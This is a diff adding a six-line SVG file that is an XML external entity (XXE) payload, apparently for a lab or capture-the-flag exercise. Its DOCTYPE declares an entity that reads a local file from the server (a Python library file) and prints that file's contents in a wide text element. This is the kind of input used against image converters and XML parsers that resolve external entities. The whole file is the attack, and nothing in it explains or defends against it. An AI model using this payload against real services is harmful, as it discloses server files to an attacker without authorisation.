@@ -1,0 +1,6 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///usr/lib/python2.7/dist-packages/lxml/__init__.py">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="8000" height="120">
+<rect width="8000" height="120" fill="white"/>
+<text x="4" y="44" font-size="22" font-family="monospace" fill="black">&xxe;</text>
+</svg>
